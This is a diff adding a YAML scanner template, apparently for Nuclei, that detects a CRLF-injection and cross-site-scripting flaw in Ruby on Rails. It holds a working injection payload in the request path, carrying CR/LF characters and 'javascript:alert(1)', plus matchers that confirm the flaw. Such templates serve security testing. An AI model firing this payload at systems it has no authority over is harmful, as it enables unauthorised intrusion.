@@ -1,0 +1,33 @@
+id: rails6-xss
+info:
+  name: Ruby on Rails - CRLF Injection and Cross-Site Scripting
+  severity: medium
+  tags:
+  - rails
+  - xss
+  - crlf
+  - hackerone
+  - vuln
+requests:
+- method: POST
+  path:
+  - '{{BaseURL}}/rails/actions?error=ActiveRecord::PendingMigrationError&action=Run%20pending%20migrations&location=%0djavascript:alert(1)//%0aaaaaa'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - javascript:alert(1)
+  - type: status
+    status:
+    - 302
+  - type: word
+    part: header
+    condition: and
+    words:
+    - 'Location: aaaaa'
+    - text/html
+fingerprint:
+  technologies:
+  - rails
